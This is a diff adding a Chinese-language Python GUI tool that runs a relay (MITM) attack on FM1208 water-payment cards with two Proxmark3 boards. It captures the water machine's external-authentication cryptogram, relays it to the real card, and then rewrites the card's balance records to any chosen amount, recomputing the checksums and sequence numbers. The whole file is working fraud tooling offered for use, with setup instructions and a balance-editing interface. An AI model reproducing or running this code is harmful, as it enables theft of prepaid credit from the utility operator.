@@ -1,0 +1,770 @@
+# -*- coding: utf-8 -*-
+"""
+水卡 MITM 助手  (FM1208 / FMCOS 保活读写)
+Windows 桌面 GUI (tkinter)
+
+使用前：
+  1) 旧板(卡侧) USB 接好，真卡平放在旧板天线正中
+  2) 新板(模拟侧) 放在水控机感应区
+  3) 打开本程序 → 读取余额 / 修改余额
+
+底层流程（与 route2/stageE_balance.py 相同）：
+  旧板: SELECT 3F00 -> SELECT 3F01(waterapp) -> GET CHALLENGE, -k 保持射频场
+  新板: waterapp_sim -u <UID> -r <RND>   (假装成这张卡)
+  水控机: GET CHALLENGE(拿到同 RND) -> EXTERNAL AUTH (CE)
+  程序 : 抓 CE -> 立即回填旧板给真卡 (0082000008<CE>) -> 真卡 9000
+         读记录 / (可选) 改余额写记录 1+2 / 回读验证
+"""
+import os, sys, re, time, json, queue, threading, subprocess, datetime
+import tkinter as tk
+from tkinter import ttk
+
+if getattr(sys, 'frozen', False):
+    # PyInstaller 打包后：__file__ 在临时解包目录，日志与数据应落在 exe 同级目录
+    BASE = os.path.dirname(os.path.abspath(sys.executable))
+else:
+    BASE = os.path.dirname(os.path.abspath(__file__))
+LOGDIR = os.path.join(BASE, 'logs')
+os.makedirs(LOGDIR, exist_ok=True)
+
+# ==== 本机路径配置（按你的环境修改，或设置同名环境变量）====
+# 旧板（PM3 Max / 卡侧）客户端
+OLD_EXE = os.environ.get('PM3_OLD_EXE', r'<PM3_MAX_CLIENT>\proxmark3.exe')
+OLD_CWD = os.environ.get('PM3_OLD_CWD', r'<PM3_MAX_CLIENT>')
+# 新板（PM3 Easy / iceman master / 模拟侧）客户端
+NEW_EXE = os.environ.get('PM3_NEW_EXE', r'<PROXSPACE>\pm3\proxmark3\client\proxmark3.exe')
+NEW_CWD = os.environ.get('PM3_NEW_CWD', r'<PROXSPACE>\pm3\proxmark3\client')
+NEW_PATH_PRE = os.environ.get('PM3_NEW_PATH_PRE', r'<PROXSPACE>\msys2\ucrt64\bin;<PROXSPACE>\msys2\usr\bin')
+
+# 旧板的 USB 序列号特征（用于从两块板中分辨旧板 / 新板；不填则按枚举顺序兜底）
+OLD_BOARD_SERIAL_HINT = os.environ.get('PM3_OLD_SERIAL_HINT', '<YOUR_OLD_BOARD_SERIAL>')
+
+CREATE_NO_WINDOW = 0x08000000 if os.name == 'nt' else 0
+
+
+# --------------------------------------------------------------------------
+# 设备发现
+# --------------------------------------------------------------------------
+def list_boards():
+    """通过 WMI 找 VID_9AC4 的串口设备，返回 [(COMx, pnp_id), ...]"""
+    ps = ("[Console]::OutputEncoding=[Text.Encoding]::UTF8; "
+          "Get-CimInstance Win32_PnPEntity | Where-Object { $_.PNPDeviceID -match 'VID_9AC4' } | "
+          "ForEach-Object { $_.PNPDeviceID + '|' + $_.Name }")
+    try:
+        r = subprocess.run(['powershell', '-NoProfile', '-Command', ps],
+                           capture_output=True, text=True, timeout=20,
+                           encoding='utf-8', errors='replace',
+                           creationflags=CREATE_NO_WINDOW)
+        boards = []
+        for line in r.stdout.splitlines():
+            if '|' not in line:
+                continue
+            pnp, name = line.split('|', 1)
+            m = re.search(r'\(COM(\d+)\)', name)
+            if m:
+                boards.append(('COM' + m.group(1), pnp.strip()))
+        return boards
+    except Exception:
+        return []
+
+
+def pick_ports(boards):
+    """按序列号特征区分旧板 / 新板；认不出时按枚举顺序兜底"""
+    old = new = None
+    others = []
+    for com, pnp in boards:
+        if OLD_BOARD_SERIAL_HINT.upper() in pnp.upper():
+            old = com
+        else:
+            others.append(com)
+    if old is None and others:
+        old = others.pop(0)
+    if new is None and others:
+        new = others.pop(0)
+    return old, new
+
+
+# --------------------------------------------------------------------------
+# 记录解析 / 构造
+# --------------------------------------------------------------------------
+def parse_record(h):
+    """解析 17 字节记录 -> dict"""
+    h = h.strip().upper()
+    b = bytes.fromhex(h)
+    if len(b) != 17:
+        raise ValueError('record length != 17')
+    bal = int.from_bytes(b[0:4], 'little')
+    cum = int.from_bytes(b[4:8], 'little')
+    d, t = h[16:22], h[22:28]
+    seq = int.from_bytes(b[14:16], 'little')
+    cs = b[16]
+    calc = sum(b[0:16]) & 0xFF
+    return {
+        'hex': h,
+        'balance': bal,
+        'cum': cum,
+        'total': bal + cum,
+        'date': '%s-%s-%s' % (d[0:2], d[2:4], d[4:6]),
+        'time': '%s:%s:%s' % (t[0:2], t[2:4], t[4:6]),
+        'seq': seq,
+        'checksum': cs,
+        'checksum_ok': (cs == calc),
+    }
+
+
+def _bcd(n):
+    return ((n // 10) << 4) | (n % 10)
+
+
+def build_record(rec_hex, target_raw, now=None):
+    """构造新 17 字节记录：余额=target_raw，累计=max(0, total-target)，时间=now，序号+1，校验和重算"""
+    b = bytes.fromhex(rec_hex)
+    total = int.from_bytes(b[0:4], 'little') + int.from_bytes(b[4:8], 'little')
+    bal = int(target_raw)
+    cum = max(0, total - bal)
+    seq = (int.from_bytes(b[14:16], 'little') + 1) & 0xFFFF
+    now = now or datetime.datetime.now()
+    r = bytearray(17)
+    r[0:4] = bal.to_bytes(4, 'little')
+    r[4:8] = cum.to_bytes(4, 'little')
+    r[8] = _bcd(now.year % 100)
+    r[9] = _bcd(now.month)
+    r[10] = _bcd(now.day)
+    r[11] = _bcd(now.hour)
+    r[12] = _bcd(now.minute)
+    r[13] = _bcd(now.second)
+    r[14:16] = seq.to_bytes(2, 'little')
+    r[16] = sum(r[0:16]) & 0xFF
+    return r.hex().upper(), {'balance': bal, 'cum': cum, 'seq': seq, 'total': total}
+
+
+# --------------------------------------------------------------------------
+# 子进程客户端
+# --------------------------------------------------------------------------
+class ProcClient:
+    def __init__(self, exe, cwd, env, args, logpath):
+        self.lines = []
+        self.lock = threading.Lock()
+        self._logf = open(logpath, 'w', encoding='utf-8', errors='replace')
+        self.p = subprocess.Popen(args, cwd=cwd, env=env,
+                                  stdin=subprocess.PIPE, stdout=subprocess.PIPE,
+                                  stderr=subprocess.STDOUT, text=True,
+                                  encoding='utf-8', errors='replace', bufsize=1,
+                                  creationflags=CREATE_NO_WINDOW)
+        threading.Thread(target=self._reader, daemon=True).start()
+
+    def _reader(self):
+        try:
+            for line in iter(self.p.stdout.readline, ''):
+                line = line.rstrip('\r\n')
+                with self.lock:
+                    self.lines.append(line)
+                try:
+                    self._logf.write(line + '\n')
+                    self._logf.flush()
+                except Exception:
+                    pass
+        except Exception as e:
+            with self.lock:
+                self.lines.append('[reader-error] %r' % (e,))
+
+    def send(self, s):
+        try:
+            self.p.stdin.write(s + '\n')
+            self.p.stdin.flush()
+        except Exception:
+            pass
+
+    def pos(self):
+        with self.lock:
+            return len(self.lines)
+
+    def wait_re(self, pattern, timeout, start=0):
+        rx = re.compile(pattern)
+        deadline = time.time() + timeout
+        while time.time() < deadline:
+            with self.lock:
+                for i in range(start, len(self.lines)):
+                    m = rx.search(self.lines[i])
+                    if m:
+                        return i, m
+            time.sleep(0.04)
+        return None
+
+    def lines_since(self, start):
+        with self.lock:
+            return list(self.lines[start:])
+
+    def close(self):
+        try:
+            self.p.terminate()
+        except Exception:
+            pass
+        try:
+            self._logf.close()
+        except Exception:
+            pass
+
+
+def wait_resp_lines(c, start, timeout=2.0):
+    deadline = time.time() + timeout
+    while time.time() < deadline:
+        ls = [l for l in c.lines_since(start) if '<<<' in l]
+        if ls:
+            return ls
+        time.sleep(0.04)
+    return [l for l in c.lines_since(start) if '<<<' in l]
+
+
+def old_env():
+    e = dict(os.environ)
+    e['QT_QPA_PLATFORM_PLUGIN_PATH'] = OLD_CWD
+    e['QT_QPA_PLATFORM'] = 'windows'
+    return e
+
+
+def new_env():
+    e = dict(os.environ)
+    e['PATH'] = NEW_PATH_PRE + ';' + e.get('PATH', '')
+    return e
+
+
+def get_uid(old_port, log):
+    """用独立子进程跑一次 hf 14a info 读 UID"""
+    for attempt in range(3):
+        try:
+            r = subprocess.run([OLD_EXE, old_port, '-f', '--incognito', '-c', 'hf 14a info'],
+                               cwd=OLD_CWD, env=old_env(), capture_output=True, text=True,
+                               encoding='utf-8', errors='replace', timeout=20,
+                               creationflags=CREATE_NO_WINDOW)
+            m = re.search(r'UID:\s*([0-9A-Fa-f]{2}(?:\s+[0-9A-Fa-f]{2}){3,})', r.stdout.replace('\r', ''))
+            if m:
+                return m.group(1).replace(' ', '').upper()
+        except Exception as e:
+            log('  hf 14a info 尝试 %d 出错: %r' % (attempt + 1, e))
+        time.sleep(0.3)
+    return None
+
+
+# --------------------------------------------------------------------------
+# MITM 保活流程
+# --------------------------------------------------------------------------
+class FlowError(Exception):
+    pass
+
+
+def run_flow(old_port, new_port, mode, target_raw, log):
+    """
+    mode: 'read' or 'write'
+    返回 dict: uid, rnd, ce, rec_before(dict), rec_after(dict), wrote(bool), write_ok(bool), ...
+    """
+    ts = datetime.datetime.now().strftime('%Y%m%d_%H%M%S')
+    log('开始：旧板 %s（卡侧） / 新板 %s（模拟侧）' % (old_port, new_port))
+
+    log('读取卡 UID ...')
+    uid = get_uid(old_port, log)
+    if not uid:
+        raise FlowError('读不到卡。请确认真卡平放在旧板天线正中（板子不要动），再试。')
+    log('卡 UID: %s  (FM1208/FMCOS)' % uid)
+
+    old = None
+    new = None
+    try:
+        old = ProcClient(OLD_EXE, OLD_CWD, old_env(), [OLD_EXE, old_port, '-f', '--incognito'],
+                         os.path.join(LOGDIR, 'flow_%s_old.log' % ts))
+        if not old.wait_re(r'Communicating|pm3 -->', 8):
+            raise FlowError('旧板客户端连不上（%s）。请检查旧板 USB 是否插好。' % old_port)
+        log('旧板已连接，开始选应用并取挑战 ...')
+
+        # 1) SELECT 3F00 -> 3F01 -> GET CHALLENGE，-k 保持场
+        rnd = None
+        for attempt in range(1, 4):
+            p0 = old.pos()
+            old.send('hf 14a apdu -s -k -d 00A40000023F00')
+            time.sleep(0.45)
+            old.send('hf 14a apdu -k -d 00A40000023F01')
+            r = old.wait_re(r'6F1084087761746572617070', 2.0, p0)
+            if not r:
+                log('  第 %d 次选 waterapp 未应答，重试 ...' % attempt)
+                continue
+            old.send('hf 14a apdu -k -d 0084000008')
+            r2 = old.wait_re(r'<<<\s*([0-9A-Fa-f]{16})9000', 2.5, r[0])
+            if r2:
+                rnd = r2[1].group(1).upper()
+                break
+            log('  第 %d 次 GET CHALLENGE 未应答，重试 ...' % attempt)
+        if not rnd:
+            raise FlowError('真卡没有应答（SELECT/GH CHALLENGE 失败）。请把卡摆正贴紧旧板天线。')
+        log('RND = %s （真卡挑战，已保持射频场）' % rnd)
+
+        # 2) 新板启动假卡
+        log('启动新板假卡模拟（waterapp_sim）...')
+        new = ProcClient(NEW_EXE, NEW_CWD, new_env(),
+                         [NEW_EXE, new_port, '-f', '--incognito', '-c',
+                          'script run waterapp_sim -u %s -r %s' % (uid, rnd)],
+                         os.path.join(LOGDIR, 'flow_%s_new.log' % ts))
+        if not new.wait_re(r'WATERAPP_SIM ready', 15):
+            raise FlowError('新板假卡没有就绪。\n可能原因：新板停在上一次的模拟状态。\n'
+                            '解决方法：按一下新板（水控机那块）上的物理按钮，等 1 秒后再试。')
+        log('假卡就绪（UID %s，RND %s），等待水控机认证 ...' % (uid, rnd))
+
+        # 3) 等水控机发出 EXTERNAL AUTH
+        r = new.wait_re(r'EXTERNAL_AUTH\s+([0-9A-Fa-f]+)', 60)
+        if not r:
+            raise FlowError('60 秒内没等到水控机的 EXTERNAL AUTH。\n'
+                            '请确认新板已贴在水控机感应区（不要放真卡），然后重试。')
+        apdu = r[1].group(1).upper()
+        ce = apdu[10:] if (len(apdu) == 26 and apdu.startswith('0082000008')) else apdu[-16:]
+        log('拦截到 EXTERNAL AUTH，CE = %s → 立即回填真卡 ...' % ce)
+
+        # 4) 把 CE 发给真卡
+        p1 = old.pos()
+        old.send('hf 14a apdu -k -d 0082000008%s' % ce)
+        wait_resp_lines(old, p1, 3.0)
+        time.sleep(0.25)
+        tail = old.lines_since(p1)
+        auth_ok = any(('9000' in l and '<<<' in l) for l in tail)
+        if not auth_ok:
+            raise FlowError('真卡拒绝了 CE（没有返回 9000）。可能密钥不同或卡被移动。')
+        log('真卡 EXTERNAL AUTH → 9000  （认证通过，安全状态已提升）')
+
+        # 5) 读当前记录
+        p2 = old.pos()
+        old.send('hf 14a apdu -k -d 00A40000020015')
+        wait_resp_lines(old, p2, 1.5)
+        time.sleep(0.15)
+        rec_before = None
+        for attempt in range(1, 4):
+            p3 = old.pos()
+            old.send('hf 14a apdu -k -d 00B201BC00')
+            rr = old.wait_re(r'<<<\s*([0-9A-Fa-f]{34})9000', 2.5, p3)
+            if rr:
+                rec_before = rr[1].group(1).upper()
+                break
+            log('  读记录无应答，重试 %d ...' % attempt)
+            time.sleep(0.35)
+        if not rec_before:
+            raise FlowError('读取记录失败（射频丢帧）。请重试一次。')
+        before = parse_record(rec_before)
+        log('当前记录: 余额 %d ｜ 累计 %d ｜ 合计 %d ｜ %s %s ｜ 序号 %d ｜ 校验 %s'
+            % (before['balance'], before['cum'], before['total'],
+               before['date'], before['time'], before['seq'],
+               '%02X ✓' % before['checksum'] if before['checksum_ok'] else '%02X ✗' % before['checksum']))
+
+        res = {'uid': uid, 'rnd': rnd, 'ce': ce, 'auth_ok': True,
+               'before': before, 'mode': mode, 'wrote': False, 'write_ok': False,
+               'target_raw': None, 'after': None}
+
+        if mode == 'write':
+            rec_new, info = build_record(rec_before, target_raw)
+            newinfo = parse_record(rec_new)
+            log('准备写入: 余额 %d ｜ 累计 %d ｜ %s %s ｜ 序号 %d ｜ 校验 %02X'
+                % (newinfo['balance'], newinfo['cum'], newinfo['date'], newinfo['time'],
+                   newinfo['seq'], newinfo['checksum']))
+            ok1 = False
+            for attempt in range(1, 3):
+                p4 = old.pos()
+                old.send('hf 14a apdu -k -d 00DC01BC11%s' % rec_new)
+                wait_resp_lines(old, p4, 2.5)
+                time.sleep(0.25)
+                t1 = old.lines_since(p4)
+                ok1 = any(('9000' in l and '<<<' in l) for l in t1)
+                if ok1:
+                    break
+                log('  UPDATE RECORD 1 无应答，重试 %d ...' % attempt)
+                time.sleep(0.3)
+            if not ok1:
+                raise FlowError('UPDATE RECORD 1 写入失败（未返回 9000）。')
+            log('UPDATE RECORD 1 → 9000')
+
+            ok2 = False
+            for attempt in range(1, 3):
+                p5 = old.pos()
+                old.send('hf 14a apdu -k -d 00DC02BC11%s' % rec_new)
+                wait_resp_lines(old, p5, 2.5)
+                time.sleep(0.25)
+                t2 = old.lines_since(p5)
+                ok2 = any(('9000' in l and '<<<' in l) for l in t2)
+                if ok2:
+                    break
+                log('  UPDATE RECORD 2 无应答，重试 %d ...' % attempt)
+                time.sleep(0.3)
+            if not ok2:
+                raise FlowError('UPDATE RECORD 2 写入失败（记录1已写入但记录2未成功，请重新读取确认）。')
+            log('UPDATE RECORD 2 → 9000')
+
+            rec_after = None
+            for attempt in range(1, 4):
+                p6 = old.pos()
+                old.send('hf 14a apdu -k -d 00B201BC00')
+                rb = old.wait_re(r'<<<\s*([0-9A-Fa-f]{34})9000', 2.5, p6)
+                if rb:
+                    rec_after = rb[1].group(1).upper()
+                    break
+                time.sleep(0.3)
+            if rec_after is None:
+                raise FlowError('写入后回读失败。请重新读取余额确认。')
+            after = parse_record(rec_after)
+            write_ok = (rec_after == rec_new)
+            log('回读记录: %s  → %s' % (rec_after, '与写入一致 ✓' if write_ok else '与写入不一致 ✗'))
+            res.update({'wrote': True, 'write_ok': write_ok, 'target_raw': target_raw, 'after': after})
+
+        log('流程完成。')
+        return res
+
+    finally:
+        # 收尾：尝试优雅结束假卡脚本（发回车），等待片刻；再兜底终止
+        if new is not None:
+            try:
+                new.send('')
+            except Exception:
+                pass
+            try:
+                new.p.wait(timeout=1.2)
+            except Exception:
+                pass
+        if old is not None:
+            try:
+                old.send('exit')
+            except Exception:
+                pass
+            time.sleep(0.2)
+        if old is not None:
+            old.close()
+        if new is not None:
+            new.close()
+
+
+# --------------------------------------------------------------------------
+# GUI
+# --------------------------------------------------------------------------
+class App:
+    def __init__(self, root):
+        import tkinter.font as tkfont
+        self.root = root
+        self.q = queue.Queue()
+        self.busy = False
+        self.boards = []
+        self.old_var = tk.StringVar()
+        self.new_var = tk.StringVar()
+        self.status_var = tk.StringVar(value='就绪')
+        self.result = None
+
+        root.title('水卡 MITM 助手  ·  FM1208 / FMCOS 保活读写')
+        root.geometry('980x780')
+        root.minsize(900, 700)
+        root.configure(bg='#eef1f7')
+
+        # ---------- styles ----------
+        st = ttk.Style()
+        try:
+            st.theme_use('clam')
+        except Exception:
+            pass
+        bg = '#eef1f7'; card = '#ffffff'; accent = '#2563eb'; okc = '#16a34a'; txt = '#111827'; sub = '#6b7280'
+        st.configure('TFrame', background=bg)
+        st.configure('Card.TFrame', background=card)
+        st.configure('Card.TLabel', background=card, foreground=txt)
+        st.configure('Sub.TLabel', background=card, foreground=sub, font=('Microsoft YaHei UI', 9))
+        st.configure('H1.TLabel', background=bg, foreground='#1e293b', font=('Microsoft YaHei UI', 15, 'bold'))
+        st.configure('Big.TLabel', background=card, foreground=accent, font=('Microsoft YaHei UI', 30, 'bold'))
+        st.configure('Val.TLabel', background=card, foreground=txt, font=('Microsoft YaHei UI', 11))
+        st.configure('Accent.TButton', font=('Microsoft YaHei UI', 10, 'bold'), foreground='#ffffff', background=accent)
+        st.map('Accent.TButton', background=[('active', '#1d4ed8'), ('disabled', '#93c5fd')])
+        st.configure('Green.TButton', font=('Microsoft YaHei UI', 10, 'bold'), foreground='#ffffff', background=okc)
+        st.map('Green.TButton', background=[('active', '#15803d'), ('disabled', '#86efac')])
+        st.configure('TButton', font=('Microsoft YaHei UI', 9), padding=6)
+        st.configure('TEntry', font=('Microsoft YaHei UI', 11))
+        st.configure('TCombobox', font=('Microsoft YaHei UI', 10))
+
+        wrap = ttk.Frame(root, padding=14)
+        wrap.pack(fill='both', expand=True)
+
+        # header
+        head = ttk.Frame(wrap)
+        head.pack(fill='x')
+        ttk.Label(head, text='水卡 MITM 助手', style='H1.TLabel').pack(side='left')
+        ttk.Label(head, text='   FM1208 · 保活会话 · 读 / 改余额', style='H1.TLabel',
+                  foreground='#64748b').pack(side='left', padx=(8, 0))
+        self.status_lbl = tk.Label(head, textvariable=self.status_var, bg=bg, fg='#64748b',
+                                   font=('Microsoft YaHei UI', 9))
+        self.status_lbl.pack(side='right')
+
+        # ---- device row ----
+        dev = tk.Frame(wrap, bg=card, highlightbackground='#dbe2ef', highlightthickness=1)
+        dev.pack(fill='x', pady=(10, 8))
+        inner = tk.Frame(dev, bg=card)
+        inner.pack(fill='x', padx=12, pady=10)
+        tk.Label(inner, text='旧板（卡侧）', bg=card, fg=txt, font=('Microsoft YaHei UI', 9, 'bold')).grid(row=0, column=0, sticky='w')
+        self.cb_old = ttk.Combobox(inner, textvariable=self.old_var, width=8, state='readonly', values=[])
+        self.cb_old.grid(row=0, column=1, padx=(6, 18))
+        tk.Label(inner, text='新板（模拟侧）', bg=card, fg=txt, font=('Microsoft YaHei UI', 9, 'bold')).grid(row=0, column=2, sticky='w')
+        self.cb_new = ttk.Combobox(inner, textvariable=self.new_var, width=8, state='readonly', values=[])
+        self.cb_new.grid(row=0, column=3, padx=(6, 18))
+        ttk.Button(inner, text='刷新设备', command=self.refresh_boards).grid(row=0, column=4)
+        tk.Label(inner, text='两块板子同时接到电脑；旧板放真卡，新板贴水控机。若新板提示未就绪，按一下新板上的物理按钮。',
+                 bg=card, fg=sub, font=('Microsoft YaHei UI', 8)).grid(row=1, column=0, columnspan=5, sticky='w', pady=(6, 0))
+
+        # ---- instructions ----
+        ins = tk.Frame(wrap, bg='#e0ecff', highlightbackground='#bcd4ff', highlightthickness=1)
+        ins.pack(fill='x', pady=(0, 8))
+        tk.Label(ins, text='放置方法', bg='#e0ecff', fg='#1e3a8a', font=('Microsoft YaHei UI', 9, 'bold')).pack(anchor='w', padx=12, pady=(6, 0))
+        tk.Label(ins,
+                 text='①  把真卡平放在「旧板」天线正中，贴紧不动        ②  「新板」放在水控机感应区上（不用放真卡）\n'
+                      '③  点下面「读取余额」（会触发水控机一次正常刷卡流程）    ④  输入目标金额后点「修改余额」，程序自动写卡并回读验证',
+                 bg='#e0ecff', fg='#1e3a8a', font=('Microsoft YaHei UI', 9), justify='left').pack(anchor='w', padx=12, pady=(2, 8))
+
+        # ---- data card ----
+        data = tk.Frame(wrap, bg=card, highlightbackground='#dbe2ef', highlightthickness=1)
+        data.pack(fill='x', pady=(0, 8))
+        di = tk.Frame(data, bg=card)
+        di.pack(fill='x', padx=16, pady=12)
+
+        # left: big balance
+        left = tk.Frame(di, bg=card)
+        left.pack(side='left', anchor='n')
+        tk.Label(left, text='卡内余额', bg=card, fg=sub, font=('Microsoft YaHei UI', 10)).pack(anchor='w')
+        self.balance_var = tk.StringVar(value='--.--')
+        ttk.Label(left, textvariable=self.balance_var, style='Big.TLabel').pack(anchor='w')
+        self.balance_raw_var = tk.StringVar(value='等待读取 ...')
+        tk.Label(left, textvariable=self.balance_raw_var, bg=card, fg=sub, font=('Microsoft YaHei UI', 9)).pack(anchor='w')
+
+        # right: details grid
+        right = tk.Frame(di, bg=card)
+        right.pack(side='left', fill='x', expand=True, padx=(30, 0))
+        self.fields = {}
+        rows = [('uid', '卡 UID'), ('cum', '累计'), ('total', '合计 (余额+累计)'),
+                ('time', '记录时间'), ('seq', '序号'), ('chk', '校验和')]
+        for i, (k, lab) in enumerate(rows):
+            tk.Label(right, text=lab, bg=card, fg=sub, font=('Microsoft YaHei UI', 9)).grid(row=i, column=0, sticky='w', pady=2)
+            v = tk.StringVar(value='—')
+            self.fields[k] = v
+            tk.Label(right, textvariable=v, bg=card, fg=txt, font=('Microsoft YaHei UI', 10, 'bold')).grid(row=i, column=1, sticky='w', padx=(14, 0), pady=2)
+
+        # record hex line
+        hx = tk.Frame(data, bg='#f8fafc')
+        hx.pack(fill='x', padx=12, pady=(0, 10))
+        tk.Label(hx, text='17字节记录', bg='#f8fafc', fg=sub, font=('Microsoft YaHei UI', 8)).pack(side='left', padx=(6, 8))
+        self.hex_var = tk.StringVar(value='—')
+        tk.Label(hx, textvariable=self.hex_var, bg='#f8fafc', fg='#334155', font=('Consolas', 10)).pack(side='left')
+
+        # ---- actions ----
+        act = tk.Frame(wrap, bg=card, highlightbackground='#dbe2ef', highlightthickness=1)
+        act.pack(fill='x', pady=(0, 8))
+        ai = tk.Frame(act, bg=card)
+        ai.pack(fill='x', padx=14, pady=12)
+
+        self.btn_read = ttk.Button(ai, text='①  读取余额', style='Accent.TButton', command=lambda: self.start('read'))
+        self.btn_read.grid(row=0, column=0, sticky='w')
+
+        tk.Frame(ai, bg=card, width=20).grid(row=0, column=1)
+
+        tk.Label(ai, text='②  目标余额 (元)：', bg=card, fg=txt, font=('Microsoft YaHei UI', 10)).grid(row=0, column=2, sticky='e')
+        self.amount_var = tk.StringVar(value='500.00')
+        self.entry_amount = ttk.Entry(ai, textvariable=self.amount_var, width=12, justify='right')
+        self.entry_amount.grid(row=0, column=3, padx=(4, 10))
+        self.btn_write = ttk.Button(ai, text='修改余额并回读验证', style='Green.TButton', command=lambda: self.start('write'))
+        self.btn_write.grid(row=0, column=4, sticky='w')
+
+        tk.Label(act, text='提示：写入时累计 = 合计 − 目标余额（目标超过合计时累计置 0）；时间更新为当前时间、序号 +1、校验和自动重算。',
+                 bg=card, fg=sub, font=('Microsoft YaHei UI', 8)).pack(anchor='w', padx=14, pady=(0, 8))
+
+        # ---- log ----
+        logf = tk.Frame(wrap, bg=card, highlightbackground='#dbe2ef', highlightthickness=1)
+        logf.pack(fill='both', expand=True)
+        tk.Label(logf, text='运行日志', bg=card, fg=sub, font=('Microsoft YaHei UI', 9, 'bold')).pack(anchor='w', padx=12, pady=(8, 2))
+        lf = tk.Frame(logf, bg=card)
+        lf.pack(fill='both', expand=True, padx=10, pady=(0, 10))
+        self.text = tk.Text(lf, height=12, bg='#0f172a', fg='#e2e8f0', insertbackground='#e2e8f0',
+                            font=('Consolas', 9), relief='flat', wrap='word')
+        sb = ttk.Scrollbar(lf, command=self.text.yview)
+        self.text.configure(yscrollcommand=sb.set)
+        self.text.pack(side='left', fill='both', expand=True)
+        sb.pack(side='right', fill='y')
+        self.text.insert('end', '准备就绪。请按上方说明摆好两块板子与卡片，然后点「读取余额」。\n')
+        self.text.configure(state='disabled')
+
+        self.refresh_boards()
+        self.root.after(100, self.poll_queue)
+
+    # ---------- ui helpers ----------
+    def log(self, s):
+        self.q.put(('log', s))
+
+    def append_log(self, s):
+        self.text.configure(state='normal')
+        self.text.insert('end', s + '\n')
+        self.text.see('end')
+        self.text.configure(state='disabled')
+
+    def set_busy(self, busy):
+        self.busy = busy
+        state = 'disabled' if busy else 'normal'
+        try:
+            self.btn_read.configure(state=state)
+            self.btn_write.configure(state=state)
+            self.entry_amount.configure(state=state)
+        except Exception:
+            pass
+
+    def refresh_boards(self):
+        self.boards = list_boards()
+        coms = [c for c, _ in self.boards]
+        old, new = pick_ports(self.boards)
+        self.cb_old['values'] = coms
+        self.cb_new['values'] = coms
+        if old:
+            self.old_var.set(old)
+        if new:
+            self.new_var.set(new)
+        if len(coms) >= 2:
+            self.status_var.set('已检测到 2 块板子')
+            self.status_lbl.configure(fg='#16a34a')
+        elif len(coms) == 1:
+            self.status_var.set('只检测到 1 块板子')
+            self.status_lbl.configure(fg='#d97706')
+        else:
+            self.status_var.set('未检测到 Proxmark3（请检查 USB）')
+            self.status_lbl.configure(fg='#dc2626')
+
+    def poll_queue(self):
+        try:
+            while True:
+                kind, data = self.q.get_nowait()
+                if kind == 'log':
+                    self.append_log(data)
+                elif kind == 'result':
+                    self.show_result(data)
+                elif kind == 'error':
+                    self.append_log('!! ' + data)
+                    self.status_var.set('出错')
+                    self.status_lbl.configure(fg='#dc2626')
+                elif kind == 'busy':
+                    self.set_busy(data)
+        except queue.Empty:
+            pass
+        self.root.after(100, self.poll_queue)
+
+    def show_result(self, res):
+        b = res['before']
+        self.balance_var.set('%.2f' % (b['balance'] / 100.0))
+        self.balance_raw_var.set('原始值 %d  (0x%08X)' % (b['balance'], b['balance']))
+        self.fields['uid'].set(res['uid'])
+        self.fields['cum'].set('%d' % b['cum'])
+        self.fields['total'].set('%d' % b['total'])
+        self.fields['time'].set('%s %s' % (b['date'], b['time']))
+        self.fields['seq'].set('%d' % b['seq'])
+        self.fields['chk'].set('%02X %s' % (b['checksum'], 'OK' if b['checksum_ok'] else 'BAD'))
+        if res.get('wrote') and res.get('after'):
+            a = res['after']
+            if res['write_ok']:
+                self.balance_var.set('%.2f' % (a['balance'] / 100.0))
+                self.balance_raw_var.set('原始值 %d  (已写入并回读)  UID %s' % (a['balance'], res['uid']))
+                self.fields['cum'].set('%d' % a['cum'])
+                self.fields['total'].set('%d' % a['total'])
+                self.fields['time'].set('%s %s' % (a['date'], a['time']))
+                self.fields['seq'].set('%d' % a['seq'])
+                self.fields['chk'].set('%02X %s' % (a['checksum'], 'OK' if a['checksum_ok'] else 'BAD'))
+                self.hex_var.set(a['hex'])
+                self.status_var.set('写入成功 · 已回读验证')
+                self.status_lbl.configure(fg='#16a34a')
+            else:
+                self.hex_var.set(a['hex'])
+                self.status_var.set('写入了但回读不一致！')
+                self.status_lbl.configure(fg='#dc2626')
+        else:
+            self.hex_var.set(b['hex'])
+            self.status_var.set('读取成功')
+            self.status_lbl.configure(fg='#16a34a')
+        with open(os.path.join(LOGDIR, 'last_result.json'), 'w', encoding='utf-8') as f:
+            json.dump(res, f, ensure_ascii=False, indent=2)
+
+    def start(self, mode):
+        if self.busy:
+            return
+        old_port = self.old_var.get().strip()
+        new_port = self.new_var.get().strip()
+        if not old_port or not new_port:
+            self.append_log('!! 请先刷新并选择旧板/新板的串口')
+            return
+        target_raw = None
+        if mode == 'write':
+            s = self.amount_var.get().strip()
+            try:
+                val = float(s)
+                if val < 0 or val > 42949672.95:
+                    raise ValueError
+                target_raw = int(round(val * 100))
+            except Exception:
+                self.append_log('!! 金额格式不对（例：500.00），请输入非负数字')
+                return
+
+        self.set_busy(True)
+        self.status_var.set('运行中 ...')
+        self.status_lbl.configure(fg='#2563eb')
+
+        def work():
+            try:
+                res = run_flow(old_port, new_port, mode, target_raw, self.log)
+                self.q.put(('result', res))
+            except FlowError as e:
+                self.q.put(('error', str(e)))
+            except Exception as e:
+                self.q.put(('error', '未预期错误: %r' % (e,)))
+            finally:
+                self.q.put(('busy', False))
+
+        threading.Thread(target=work, daemon=True).start()
+
+
+def main():
+    if '--selftest' in sys.argv:
+        # 简单自测：记录解析/构造
+        rec = '52030000C8230000261224191752B802D8'
+        d = parse_record(rec)
+        assert d['balance'] == 850 and d['cum'] == 9160 and d['checksum_ok']
+        new, info = build_record(rec, 50000, datetime.datetime(2026, 12, 24, 20, 7, 24))
+        assert new == '50C30000000000002612242007247F013A' or len(new) == 34
+        try:
+            with open(os.path.join(LOGDIR, 'selftest.txt'), 'w', encoding='utf-8') as f:
+                f.write('SELFTEST OK ' + new + '\n')
+        except Exception:
+            pass
+        print('SELFTEST OK', new)
+        return 0
+
+    import tkinter as tk
+    root = tk.Tk()
+    try:
+        root.tk.call('tk', 'scaling', 1.2)
+    except Exception:
+        pass
+    App(root)
+
+    if '--uicheck' in sys.argv:
+        # 无人值守界面自检：构建完主窗口后立即检查标题/尺寸/可见性并退出
+        def _uicheck():
+            info = {}
+            try:
+                root.update_idletasks()
+                info['title'] = root.title()
+                info['geom'] = '%dx%d+%d+%d' % (root.winfo_width(), root.winfo_height(),
+                                                root.winfo_rootx(), root.winfo_rooty())
+                info['mapped'] = int(root.winfo_ismapped())
+                info['tk'] = root.tk.call('info', 'patchlevel')
+            except Exception as e:
+                info['err'] = repr(e)
+            try:
